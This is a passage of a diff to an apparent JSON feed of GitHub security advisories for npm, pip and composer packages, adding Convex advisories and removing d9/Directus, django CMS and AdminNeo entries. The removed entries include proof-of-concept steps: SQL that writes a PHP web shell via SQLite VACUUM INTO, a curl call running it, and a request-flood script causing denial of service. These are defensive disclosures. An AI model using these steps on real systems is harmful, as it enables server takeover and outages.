version directly:\n  https://github.com/convex/convex-backend/blob/6b0fa7556950b44ebffc52bcb9b4ef11c7047d7e/npm-packages/convex/src/cli/lib/localDeployment/run.ts#L463-L466\n- `npx convex dev` uses the stored version when the user declines the \"Upgrade now?\" prompt:\n  https://github.com/convex/convex-backend/blob/6b0fa7556950b44ebffc52bcb9b4ef11c7047d7e/npm-packages/convex/src/cli/lib/localDeployment/upgrade.ts#L90-L96\n  For local deployments of logged-in users,",
+      "publishedAt": "2026-12-14T16:13:57Z",
+      "updatedAt": "2026-12-14T16:14:00Z",
+      "url": "https://github.com/advisories/GHSA-9mw5-7p28-rvv4",
+      "references": [
+        "https://github.com/convex/convex-backend/security/advisories/GHSA-9mw5-7p28-rvv4",
+        "https://github.com/convex/convex-backend/commit/6a287a338fa7a581e065e5cbd52c9a3df97062f0",
+        "https://github.com/advisories/GHSA-9mw5-7p28-rvv4"
+      ],
+      "patchUrls": [
+        "https://github.com/convex/convex-backend/commit/6a287a338fa7a581e065e5cbd52c9a3df97062f0"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "convex",
+          "ge": "1.32.0",
+          "lt": "1.48.0",
+          "id": "GHSA-9mw5-7p28-rvv4",
+          "ghsaId": "GHSA-9mw5-7p28-rvv4",
+          "cwe": "CWE-23",
+          "sev": "medium",
+          "note": "Convex CLI improperly validates local deployment backend versions"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
+      "id": "GHSA-579h-4cfp-fh53",
+      "ghsaId": "GHSA-579h-4cfp-fh53",
+      "cve": null,
+      "cwe": "CWE-639",
+      "sev": "high",
+      "summary": "convex-dev/auth: Unauthorized cross-table document modification via caller-controlled IDs",
+      "description": "### Impact\nAn unauthenticated caller could delete or modify a document in any table by ID. Convex IDs can't be guessed, but are often available within apps that query data.\n\n### Patches\nUpgrading to v0.0.96 closes the attack vector with no further changes required.\n\n### Workarounds\nIf unable to upgrade, replace the `store` export in `convex/auth.ts` with a wrapper that checks IDs before calling the library. This requires `convex` 1.17 or later.\n\n```ts\n// convex/auth.ts\nimport { convexAuth } from \"@convex-dev/auth/server\";\nimport { v } from \"convex/values\";\nimport { internal } from \"./_generated/api\";\nimport { internalMutation } from \"./_generated/server\";\n\nexport const { auth, signIn, signOut, store: authStore, isAuthenticated } =\n  convexAuth({\n    // your existing config\n  });\n\nexport const store = internalMutation({\n  args: { args: v.any() },\n  handler: async (ctx, { args }): Promise<any> => {\n    if (args.type === \"refreshSession\") {\n      const [refreshTokenId, sessionId] = args.refreshToken.split(\"|\");\n      if (\n        ctx.db.normalizeId(\"authRefreshTokens\", refreshTokenId) === null ||\n        ctx.db.normalizeId(\"authSessions\", sessionId) === null\n      ) {\n        return null;\n      }\n    }\n    if (\n      args.type === \"verifierSignature\" &&\n      ctx.db.normalizeId(\"authVerifiers\", args.verifier) === null\n    ) {\n      throw new Error(\"Invalid verifier\");\n    }\n    return await ctx.runMutation(internal.auth.authStore, { args });\n  },\n});\n```\n\nAfter upgrading to v0.0.96, delete the wrapper and export the library's `store` under the name `store`.",
+      "publishedAt": "2026-12-14T16:11:20Z",
+      "updatedAt": "2026-12-14T16:11:22Z",
+      "url": "https://github.com/advisories/GHSA-579h-4cfp-fh53",
+      "references": [
+        "https://github.com/get-convex/convex-auth/security/advisories/GHSA-579h-4cfp-fh53",
+        "https://github.com/convex/convex-auth/pull/665",
+        "https://github.com/convex/convex-auth/commit/d2c2b827064405be7fadd7cba4245cdc1cfca4f2",
+        "https://github.com/convex/convex-auth/releases/tag/v0.0.96",
+        "https://github.com/advisories/GHSA-579h-4cfp-fh53"
+      ],
+      "patchUrls": [
+        "https://github.com/convex/convex-auth/pull/665",
+        "https://github.com/convex/convex-auth/commit/d2c2b827064405be7fadd7cba4245cdc1cfca4f2"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "@convex-dev/auth",
+          "lt": "0.0.96",
+          "id": "GHSA-579h-4cfp-fh53",
+          "ghsaId": "GHSA-579h-4cfp-fh53",
+          "cwe": "CWE-639",
+          "sev": "high",
+          "note": "convex-dev/auth: Unauthorized cross-table document modification via caller-controlled IDs"
+        }
+      ],
+      "kev": false,
+      "epss": 0
+    },
+    {
       "id": "GHSA-qw8j-4xj7-6f28",
       "ghsaId": "GHSA-qw8j-4xj7-6f28",
       "cve": null,
@@ -52059,360 +52356,6 @@
           "cwe": "CWE-770",
           "sev": "medium",
           "note": "d9: Directus's S3 assets become unavailable after a burst of malformed transformations"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-hf4r-j8mx-g7pj",
-      "ghsaId": "GHSA-hf4r-j8mx-g7pj",
-      "cve": null,
-      "cwe": "CWE-770",
-      "sev": "medium",
-      "summary": "d9: Directus's S3 assets become unavailable after a burst of HEAD requests",
-      "description": "> Port of upstream [GHSA-rv78-qqrq-73m5](https://github.com/advisories/GHSA-rv78-qqrq-73m5) (CVE-2025-30350). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #475, released in `@wbce-d9/api` 12.7.3, `@wbce-d9/storage-driver-s3` 10.0.6, `@wbce-d9/directus9` 12.0.25.\n\n### Summary\nThere's some tools that use Directus to sync content and assets.\nSome of those tools use HEAD method, like Shopify, to check the existence of files.\nAlthough, when making many HEAD requests at once, at some point, all assets are being served as 403.\n\n### Details\nWhen I was investigating this issue, I have found that after the burst of HEAD requests, the amount of `sockets` held on [Agent on NodeHttpHandler](https://github.com/smithy-lang/smithy-typescript/blob/main/packages/node-http-handler/src/node-http-handler.ts#L189) was always equal to [`STORAGE_CLOUD_MAX_SOCKETS`](https://github.com/directus/directus/blob/main/packages/storage-driver-s3/src/index.ts#L89) making it impossible to have new connections causing assets to be inaccessible.\n\nAfter looking into this [issue on AWS SDK](https://github.com/aws/aws-sdk-js-v3/issues/6691) I found that if the [stream is requested](https://github.com/directus/directus/blob/main/api/src/services/assets.ts#L213), it needs to be consumed otherwise will hang forever. And as can be [seen here](https://github.com/directus/directus/blob/main/api/src/controllers/assets.ts#L233-L238) the stream is not consumed.\n\nThe [timeouts set here](https://github.com/directus/directus/blob/main/packages/storage-driver-s3/src/index.ts#L87-L88)  had no noticeable effect on tests made.\n\n### PoC\nThis can be easily reproduced with the following steps:\n- setup AWS S3 storage\n- set STORAGE_CLOUD_MAX_SOCKETS: \"50\" (this value is lower than default for easier reproduction)\n- upload a file to your project\n- run this file (Replace the the file ID with the one you just uploaded):\n```ts\nimport axios from \"axios\";\n\nasync function start() {\n  Array.from({ length: 400 }, (_, i) => {\n    axios\n      .head(\n        \"http://localhost:8055/assets/e536aa35-3a81-4fa9-b856-3780584d38d8\"\n      )\n      .then(() => console.log(\"✅\"))\n      .catch((e) =>\n        console.log(\"⛔\", e.response?.status || e.code || e.message)\n      );\n  });\n}\n\nstart();\n```\n\nHere's an example:\n\nhttps://github.com/user-attachments/assets/29d65bf0-5637-478f-a215-083c2ded3753\n\n\n\n\n### Impact\nThis causes denial of assets for all policies of Directus, including Admin and Public.",
-      "publishedAt": "2026-12-09T22:22:59Z",
-      "updatedAt": "2026-12-09T22:23:02Z",
-      "url": "https://github.com/advisories/GHSA-hf4r-j8mx-g7pj",
-      "references": [
-        "https://github.com/LaWebcapsule/d9/security/advisories/GHSA-hf4r-j8mx-g7pj",
-        "https://github.com/LaWebcapsule/d9/pull/475",
-        "https://github.com/LaWebcapsule/d9/commit/7914db700b5134d019074a18b958480d5819e0fd",
-        "https://github.com/advisories/GHSA-hf4r-j8mx-g7pj"
-      ],
-      "patchUrls": [
-        "https://github.com/LaWebcapsule/d9/pull/475",
-        "https://github.com/LaWebcapsule/d9/commit/7914db700b5134d019074a18b958480d5819e0fd"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/api",
-          "lt": "12.7.3",
-          "id": "GHSA-hf4r-j8mx-g7pj",
-          "ghsaId": "GHSA-hf4r-j8mx-g7pj",
-          "cwe": "CWE-770",
-          "sev": "medium",
-          "note": "d9: Directus's S3 assets become unavailable after a burst of HEAD requests"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/storage-driver-s3",
-          "lt": "10.0.6",
-          "id": "GHSA-hf4r-j8mx-g7pj",
-          "ghsaId": "GHSA-hf4r-j8mx-g7pj",
-          "cwe": "CWE-770",
-          "sev": "medium",
-          "note": "d9: Directus's S3 assets become unavailable after a burst of HEAD requests"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/directus9",
-          "lt": "12.0.25",
-          "id": "GHSA-hf4r-j8mx-g7pj",
-          "ghsaId": "GHSA-hf4r-j8mx-g7pj",
-          "cwe": "CWE-770",
-          "sev": "medium",
-          "note": "d9: Directus's S3 assets become unavailable after a burst of HEAD requests"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-xmvp-c3mm-c5m6",
-      "ghsaId": "GHSA-xmvp-c3mm-c5m6",
-      "cve": null,
-      "cwe": "CWE-200",
-      "sev": "medium",
-      "summary": "d9: Directus tokens are not redacted in Flow logs, exposing session credentials to all admin",
-      "description": "> Port of upstream [GHSA-f24x-rm6g-3w5v](https://github.com/advisories/GHSA-f24x-rm6g-3w5v) (CVE-2025-53886). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #465, released in `@wbce-d9/api` 12.7.3, `@wbce-d9/directus9` 12.0.25.\n\n### Summary\n\nWhen using Directus Flows with the WebHook trigger, all incoming request details are logged including security sensitive data like access and refresh tokens in cookies.\n\n### Impact\n\nMalicious admins with access to the logs can hijack the user sessions within the token expiration time of them triggering the Flow.",
-      "publishedAt": "2026-12-09T22:22:01Z",
-      "updatedAt": "2026-12-09T22:22:04Z",
-      "url": "https://github.com/advisories/GHSA-xmvp-c3mm-c5m6",
-      "references": [
-        "https://github.com/LaWebcapsule/d9/security/advisories/GHSA-xmvp-c3mm-c5m6",
-        "https://github.com/LaWebcapsule/d9/pull/465",
-        "https://github.com/LaWebcapsule/d9/commit/ff27c30fa40a919dfe24a9968bd06eeb9b68a965",
-        "https://github.com/advisories/GHSA-xmvp-c3mm-c5m6"
-      ],
-      "patchUrls": [
-        "https://github.com/LaWebcapsule/d9/pull/465",
-        "https://github.com/LaWebcapsule/d9/commit/ff27c30fa40a919dfe24a9968bd06eeb9b68a965"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/api",
-          "lt": "12.7.3",
-          "id": "GHSA-xmvp-c3mm-c5m6",
-          "ghsaId": "GHSA-xmvp-c3mm-c5m6",
-          "cwe": "CWE-200",
-          "sev": "medium",
-          "note": "d9: Directus tokens are not redacted in Flow logs, exposing session credentials to all admin"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/directus9",
-          "lt": "12.0.25",
-          "id": "GHSA-xmvp-c3mm-c5m6",
-          "ghsaId": "GHSA-xmvp-c3mm-c5m6",
-          "cwe": "CWE-200",
-          "sev": "medium",
-          "note": "d9: Directus tokens are not redacted in Flow logs, exposing session credentials to all admin"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-mpqv-hhgh-5rvm",
-      "ghsaId": "GHSA-mpqv-hhgh-5rvm",
-      "cve": null,
-      "cwe": "CWE-269",
-      "sev": "medium",
-      "summary": "d9: Directus allows privilege escalation using Share feature",
-      "description": "> Port of upstream [GHSA-pmf4-v838-29hg](https://github.com/advisories/GHSA-pmf4-v838-29hg) (CVE-2025-24353). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #443, released in `@wbce-d9/app` 11.2.1.\n\n### Summary\nWhen sharing an item, user can specify an arbitrary role. It allows user to use a higher-privileged role to see fields that otherwise the user should not be able to see.\n\n### Details\nSpecifying `role` on share should be available only for admins. The current flow has a security flaw.\n\nEach other role should allow to share only in the context of the same role. As there is no role hierarchy in Directus, it is impossible to tell which role is _higher_ or _lower_, so only admins should be able to specify the role for share.\n\nOptionally, instead of specifying a role, shareer* should be able to specify which fields (limited to fields shareer sees) are available on shared item. Similarily to import.\n\n*_shareer_ - a person that creates a share link to item\n\n### PoC\n1. Create a collection with a secret field. \n2. Create role A that sees the secret field\n3. Create role B that does not see the secret field, but can use share feature.\n4. Create item with secret field filled. \n5. Use account with role B to share the object as role A and gain unauthorized access to secret value.\n\nHere's video example: https://www.youtube.com/watch?v=DbV4IxbWzN4\nI had to upload it to YouTube, because GitHub allows only 10MB videos.\n\n### Impact\nImpacted are instances that use the share feature and have specific roles hierarchy and fields that are not visible for certain roles.",
-      "publishedAt": "2026-12-09T22:21:28Z",
-      "updatedAt": "2026-12-09T22:21:30Z",
-      "url": "https://github.com/advisories/GHSA-mpqv-hhgh-5rvm",
-      "references": [
-        "https://github.com/LaWebcapsule/d9/security/advisories/GHSA-mpqv-hhgh-5rvm",
-        "https://github.com/LaWebcapsule/d9/pull/443",
-        "https://github.com/LaWebcapsule/d9/commit/d0e4fc0dfb66ccaa8238ed609576dc24bbd788d7",
-        "https://github.com/advisories/GHSA-mpqv-hhgh-5rvm"
-      ],
-      "patchUrls": [
-        "https://github.com/LaWebcapsule/d9/pull/443",
-        "https://github.com/LaWebcapsule/d9/commit/d0e4fc0dfb66ccaa8238ed609576dc24bbd788d7"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/app",
-          "lt": "11.3.0",
-          "id": "GHSA-mpqv-hhgh-5rvm",
-          "ghsaId": "GHSA-mpqv-hhgh-5rvm",
-          "cwe": "CWE-269",
-          "sev": "medium",
-          "note": "d9: Directus allows privilege escalation using Share feature"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-r4h7-v3cc-86rw",
-      "ghsaId": "GHSA-r4h7-v3cc-86rw",
-      "cve": null,
-      "cwe": "CWE-532",
-      "sev": "medium",
-      "summary": "d9: Directus is vulnerable to sensitive data exposure as user data is not being redacted when logged",
-      "description": "> Port of upstream [GHSA-x3vm-88hf-gpxp](https://github.com/advisories/GHSA-x3vm-88hf-gpxp) (CVE-2025-53885). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #438, released in `@wbce-d9/api` 12.6.2.\n\n### Summary\n\nWhen using Directus Flows to handle CRUD events for users it is possible to log the incoming data to console using the \"Log to Console\" operation and a template string. \n\n### Impact\n\nMalicious admins can log sensitive data from other users when they are created or updated.\n\n### Workarounds\nAvoid logging sensitive data to the console outside the context of development.",
-      "publishedAt": "2026-12-09T22:20:40Z",
-      "updatedAt": "2026-12-09T22:20:43Z",
-      "url": "https://github.com/advisories/GHSA-r4h7-v3cc-86rw",
-      "references": [
-        "https://github.com/LaWebcapsule/d9/security/advisories/GHSA-r4h7-v3cc-86rw",
-        "https://github.com/LaWebcapsule/d9/pull/438",
-        "https://github.com/LaWebcapsule/d9/commit/16aa3cb19341edf981582527a2ea13d3ed54b76c",
-        "https://github.com/advisories/GHSA-r4h7-v3cc-86rw"
-      ],
-      "patchUrls": [
-        "https://github.com/LaWebcapsule/d9/pull/438",
-        "https://github.com/LaWebcapsule/d9/commit/16aa3cb19341edf981582527a2ea13d3ed54b76c"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/api",
-          "lt": "12.7.0",
-          "id": "GHSA-r4h7-v3cc-86rw",
-          "ghsaId": "GHSA-r4h7-v3cc-86rw",
-          "cwe": "CWE-532",
-          "sev": "medium",
-          "note": "d9: Directus is vulnerable to sensitive data exposure as user data is not being redacted when logged"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-145479",
-      "ghsaId": "GHSA-9v9p-pxh4-qxj9",
-      "cve": "CVE-2026-145479",
-      "cwe": "CWE-22",
-      "sev": "medium",
-      "summary": "d9: Client-controlled `id` on file create becomes the storage-key prefix; prefix-based delete/replace can affect other objects",
-      "description": "### Summary\nOn file create, the `id` field is only auto-generated when empty, so a client-supplied `id` flows directly into the storage key. Delete and replace operate on the key **prefix**, not the exact key. By choosing a short or prefixing `id`, a caller with create permission can create a record whose deletion also removes unrelated objects sharing that prefix.\n\n### Details\n- `api/src/services/payload.ts:69-72`: the `uuid` special only generates a value on\n  create when none is supplied, so a client-provided `id` is kept.\n- `api/src/services/files.ts:79`: the storage key is `primaryKey + extension`.\n- `api/src/services/files.ts:69-71` (replace) and `:338-339` (delete): both iterate\n  `disk.list(<id>)` and delete every match, i.e. a prefix match.\n- `packages/storage-driver-local/src/index.ts:102,108-110`: the local driver's prefix\n  comparison is case-insensitive and recursive.\n\n### PoC\nAs a user with create permission on `directus_files`:\n1. Create a file supplying a crafted short `id` that is a prefix of existing storage\n   keys.\n2. Delete that file. The prefix-based delete (`disk.list(id)`) removes all objects whose\n   key starts with the crafted prefix, including unrelated files.\n\n### Impact\nExternal control of file path / integrity and availability impact on stored files (CWE-73, CWE-22). A create-capable user can cause deletion of other users' stored objects.\n\n**Suggested fix:** always generate `id` server-side on create (ignore client `id`) or strictly validate it as a full UUID; make delete/replace target the exact storage key rather than a prefix.",
-      "publishedAt": "2026-12-09T22:20:00Z",
-      "updatedAt": "2026-12-09T22:20:03Z",
-      "url": "https://github.com/advisories/GHSA-9v9p-pxh4-qxj9",
-      "references": [
-        "https://github.com/LaWebcapsule/d9/security/advisories/GHSA-9v9p-pxh4-qxj9",
-        "https://github.com/LaWebcapsule/d9/commit/7792afba141f9bd9249b132b16a40eba2d00a7b1",
-        "https://github.com/advisories/GHSA-9v9p-pxh4-qxj9"
-      ],
-      "patchUrls": [
-        "https://github.com/LaWebcapsule/d9/commit/7792afba141f9bd9249b132b16a40eba2d00a7b1"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/api",
-          "lt": "12.7.0",
-          "id": "CVE-2026-145479",
-          "ghsaId": "GHSA-9v9p-pxh4-qxj9",
-          "cve": "CVE-2026-145479",
-          "cwe": "CWE-22",
-          "sev": "medium",
-          "note": "d9: Client-controlled `id` on file create becomes the storage-key prefix; prefix-based delete/replace can affect other objects"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@wbce-d9/directus9",
-          "lt": "12.0.22",
-          "id": "CVE-2026-145479",
-          "ghsaId": "GHSA-9v9p-pxh4-qxj9",
-          "cve": "CVE-2026-145479",
-          "cwe": "CWE-22",
-          "sev": "medium",
-          "note": "d9: Client-controlled `id` on file create becomes the storage-key prefix; prefix-based delete/replace can affect other objects"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-mgv8-5r6j-2gjq",
-      "ghsaId": "GHSA-mgv8-5r6j-2gjq",
-      "cve": null,
-      "cwe": "CWE-79",
-      "sev": "medium",
-      "summary": "django CMS stored XSS in page deletion confirmation allows editor-to-administrator privilege escalation",
-      "description": "## Affected version notes\n\nVerified by inspecting `cms/admin/pageadmin.py` at every release tag. The vulnerable branch was\nintroduced by df4066639 (“fix: Added the new delete confirmation for pages also to delete\ntranslation”, #8111, 2025-01-30) and is present in every 5.0.x and 5.1.x release.\n\n---\n\n## Summary\n\nA user with permission to change pages can store HTML in a page's URL path via the **Overwrite URL**\nfield. The page delete confirmation screen renders that value without escaping, so the markup\nexecutes in the browser of any user who opens the confirmation screen for that page — typically an\nadministrator. This allows an ordinary content editor to escalate to administrator.\n\n## Impact\n\n`PageDeleteMessageMixin.get_deleted_objects()` in `cms/admin/pageadmin.py` applies `mark_safe()` to\nthe display string for related `PageUrl` objects. Because `PageUrl` is not registered in the Django\nadmin, `django.contrib.admin.utils.get_deleted_objects()` builds that entry as a plain, unescaped\n`\"%s: %s\" % (verbose_name, obj)` string. Marking it safe means the stored path is emitted as markup\nby `{{ deleted_objects|unordered_list }}`.\n\nScripts executing on the admin origin in an administrator's session cannot read the session cookie\n(`HttpOnly`), but can read the CSRF token and issue authenticated requests as that administrator —\nfor example creating a superuser or granting permissions. The practical outcome is full escalation\nfrom editor to administrator.\n\n**Who can exploit it:** any staff user who can change at least one page. This holds under both\npermission models:\n\n- With `CMS_PERMISSION = False` (the shipped default), the Django model permission `cms.change_page`\n  is sufficient.\n- With `CMS_PERMISSION = True`, a user granted change rights on a page via `PagePermission` can\n  poison that page. **Enabling `CMS_PERMISSION` is not a mitigation**; it only limits which pages an\n  attacker can target to the ones they may already edit.\n\n**Who is affected:** any user with delete permission on the poisoned page who opens its delete\nconfirmation screen.\n\n**Scope of the sink.** Only the `PageAdmin` delete confirmation\n(`/admin/cms/page/<id>/delete/`) renders the vulnerable entry. The `PageContentAdmin` delete view\n(deleting a translation) does not, because `PageUrl` relates to `Page` rather than `PageContent` and\nis therefore absent from the collected objects. The changelist `delete_selected` action is not\nexposed on these admins.\n\n## Attack scenario\n\n1. An editor sets ",
-      "publishedAt": "2026-12-09T22:00:02Z",
-      "updatedAt": "2026-12-09T22:00:05Z",
-      "url": "https://github.com/advisories/GHSA-mgv8-5r6j-2gjq",
-      "references": [
-        "https://github.com/django-cms/django-cms/security/advisories/GHSA-mgv8-5r6j-2gjq",
-        "https://github.com/django-cms/django-cms/pull/8888",
-        "https://github.com/django-cms/django-cms/commit/7f6f3a7f2aa602fc8d5d26c0d63feefccdec58b1",
-        "https://github.com/django-cms/django-cms/releases/tag/5.0.13",
-        "https://github.com/django-cms/django-cms/releases/tag/5.1.3",
-        "https://github.com/advisories/GHSA-mgv8-5r6j-2gjq"
-      ],
-      "patchUrls": [
-        "https://github.com/django-cms/django-cms/pull/8888",
-        "https://github.com/django-cms/django-cms/commit/7f6f3a7f2aa602fc8d5d26c0d63feefccdec58b1"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "django-cms",
-          "ge": "5.0.0",
-          "lt": "5.0.13",
-          "id": "GHSA-mgv8-5r6j-2gjq",
-          "ghsaId": "GHSA-mgv8-5r6j-2gjq",
-          "cwe": "CWE-79",
-          "sev": "medium",
-          "note": "django CMS stored XSS in page deletion confirmation allows editor-to-administrator privilege escalation"
-        },
-        {
-          "ecosystem": "pip",
-          "name": "django-cms",
-          "ge": "5.1.0a1",
-          "lt": "5.1.3",
-          "id": "GHSA-mgv8-5r6j-2gjq",
-          "ghsaId": "GHSA-mgv8-5r6j-2gjq",
-          "cwe": "CWE-79",
-          "sev": "medium",
-          "note": "django CMS stored XSS in page deletion confirmation allows editor-to-administrator privilege escalation"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "CVE-2026-96630",
-      "ghsaId": "GHSA-q5mp-gfjf-cf2j",
-      "cve": "CVE-2026-96630",
-      "cwe": "CWE-184",
-      "sev": "high",
-      "summary": "AdminNeo: RCE via SQLite VACUUM INTO (ATTACH Blocklist Bypass)",
-      "description": "## Summary\nAdminer blocks `ATTACH` queries for SQLite to prevent arbitrary file creation. However, `VACUUM INTO` is not blocked and achieves the same result: writing a database file containing attacker-controlled PHP code to any path with any extension. An authenticated SQLite user can write a web shell to the web root and execute commands.\n\nOriginally reported in Adminer: [GHSA-q4f2-39gr-45jh](https://github.com/vrana/adminer/security/advisories/GHSA-gmx3-g29w-77wf)\n\n## Root Cause\nsql.inc.php, line 146:\n\n```php\nif (DIALECT == \"sqlite\" && preg_match(\"~^$space*+ATTACH\\\\b~i\", $q, $match)) {\n    // blocked\n}\n```\n\nOnly `ATTACH` is in the blocklist. `VACUUM INTO` (available since SQLite 3.27.0) writes the entire database to a new file at an arbitrary path with an arbitrary extension. It is not checked.\n\n## Steps To Reproduce\n\n### 1.  Login to SQLite\n1. Open AdminNeo and select driver: **SQLite**\n2. Login and create a new database (e.g., `stage.db`)\n\n### 2. Inject PHP code and write the shell\n\nNavigate to **SQL command** and execute:\n\n```sql\nCREATE TABLE \"<?php system($_GET['c']); ?>\" (i int);\nVACUUM INTO '/var/www/html/shell.php';\n```\n\nThe SQLite file is written to `/var/www/html/shell.php`. The table name containing `<?php` appears as raw bytes in the file. PHP's parser finds and executes it.\n\n### 3. Execute commands\n\n```shell\ncurl \"http://TARGET/shell.php?c=id\"\n# uid=0(root) gid=0(root) groups=0(root)\n```\n\n## Collaborator Request\n\nThis vulnerability was discovered jointly with Yashar Shahinzadeh (GitHub: @voorivex). Could you please add him as a collaborator on this advisory and credit him as a co-discoverer? Thank you!",
-      "publishedAt": "2026-10-30T22:51:37Z",
-      "updatedAt": "2026-12-09T21:17:18Z",
-      "url": "https://github.com/advisories/GHSA-q5mp-gfjf-cf2j",
-      "references": [
-        "https://github.com/adminneo-org/adminneo/security/advisories/GHSA-q5mp-gfjf-cf2j",
-        "https://github.com/adminneo-org/adminneo/commit/cf45efb3ac34e5e7b699cdc996f6eec2814ccda1",
-        "https://github.com/adminneo-org/adminneo/releases/tag/v5.5.1",
-        "https://github.com/advisories/GHSA-q5mp-gfjf-cf2j"
-      ],
-      "patchUrls": [
-        "https://github.com/adminneo-org/adminneo/commit/cf45efb3ac34e5e7b699cdc996f6eec2814ccda1"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "adminneo-org/adminneo",
-          "lt": "5.5.1",
-          "id": "CVE-2026-96630",
-          "ghsaId": "GHSA-q5mp-gfjf-cf2j",
-          "cve": "CVE-2026-96630",
-          "cwe": "CWE-184",
-          "sev": "high",
-          "note": "AdminNeo: RCE via SQLite VACUUM INTO (ATTACH Blocklist Bypass)"
-        }
-      ],
-      "kev": false,
-      "epss": 0
-    },
-    {
-      "id": "GHSA-vwcw-r26r-22cc",
-      "ghsaId": "GHSA-vwcw-r26r-22cc",
-      "cve": null,
-      "cwe": "CWE-269",
-      "sev": "high",
-      "summary": "Delegated django CMS administrators can take over superuser accounts",
-      "description": "## Summary\n\nWhen the CMS permission system is enabled (`CMS_PERMISSION = True`), a staff user who has been delegated user management rights can change the password of a **superuser** account through the \"Users (page)\" admin, and then log in as that superuser. This converts a scoped, delegated administrator into a full site administrator.\n\n## Details\n\ndjango-cms builds a delegation hierarchy on top of Django's admin. `PageUserAdmin` restricts what a delegated administrator may see and do to the set of *subordinate* users returned by `cms.utils.permissions.get_subordinate_users()`.\n\nThat function had no notion of superusers being off-limits. At the top of the hierarchy it returned every user in the system:\n\n```python\n# cms/utils/permissions.py (before the fix)\nif user_level == ROOT_USER_LEVEL:\n    return get_user_model().objects.all()   # includes superusers\n```\n\n`ROOT_USER_LEVEL` is reached by any user holding a `GlobalPagePermission` with `can_change_permissions=True` — not just superusers (`get_user_permission_level()`, `cms/utils/permissions.py`).\n\n`PageUserAdmin.get_queryset()` filters on that set, so superuser `PageUser` records appeared in the changelist and were resolvable by `get_object()`.\n\n`PageUserAdmin` did guard the *edit form*: `get_readonly_fields()` adds `is_superuser` to the read-only fields for non-superusers, so a delegated administrator could not grant themselves the superuser flag. But Django's `UserAdmin.user_change_password()` is a separate endpoint (`<id>/password/`) whose only authorisation check is `has_change_permission(request, user)` — which returned `True`, because the superuser was considered a subordinate. The read-only field guard does not apply there.\n\nThe two protections were therefore inconsistent: the flag could not be granted, but the account holding it could simply be taken over.\n\nNote the deeper issue is not limited to the password endpoint. Because superusers were in the subordinate queryset, a delegated administrator could also open the superuser's change form and alter its username or email address, opening a second route to takeover via the password reset flow.\n\n### Preconditions\n\nAll of the following must hold:\n\n1. `CMS_PERMISSION = True`.\n2. The attacker is an authenticated staff user holding the `cms.change_pageuser` model    permission **and** `GlobalPagePermission(can_change_permissions=True)` (or an    equivalent `PagePermission` at a level above the target).\n3. The victim superuser exists as a `PageUser` ro",
-      "publishedAt": "2026-12-09T00:46:30Z",
-      "updatedAt": "2026-12-09T00:46:33Z",
-      "url": "https://github.com/advisories/GHSA-vwcw-r26r-22cc",
-      "references": [
-        "https://github.com/django-cms/django-cms/security/advisories/GHSA-vwcw-r26r-22cc",
-        "https://github.com/django-cms/django-cms/commit/be0baa565572d82ca1290b22bb3ad5eb8129a347",
-        "https://github.com/django-cms/django-cms/releases/tag/5.0.10",
-        "https://github.com/django-cms/django-cms/releases/tag/5.1.1",
-        "https://github.com/advisories/GHSA-vwcw-r26r-22cc"
-      ],
-      "patchUrls": [
-        "https://github.com/django-cms/django-cms/commit/be0baa565572d82ca1290b22bb3ad5eb8129a347"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "django-cms",
-          "ge": "3.0",
-          "lt": "5.0.10",
-          "id": "GHSA-vwcw-r26r-22cc",
-          "ghsaId": "GHSA-vwcw-r26r-22cc",
-          "cwe": "CWE-269",
-          "sev": "high",
-          "note": "Delegated django CMS administrators can take over superuser accounts"
-        },
-        {
-          "ecosystem": "pip",
-          "name": "django-cms",
-          "ge": "5.1.0",
-          "lt": "5.1.1",
-          "id": "GHSA-vwcw-r26r-22cc",
-          "ghsaId": "GHSA-vwcw-r26r-22cc",
-          "cwe": "CWE-269",
-          "sev": "high",
-          "note": "Delegated django CMS administrators can take over superuser accounts"
         }
       ],
       "kev": false,
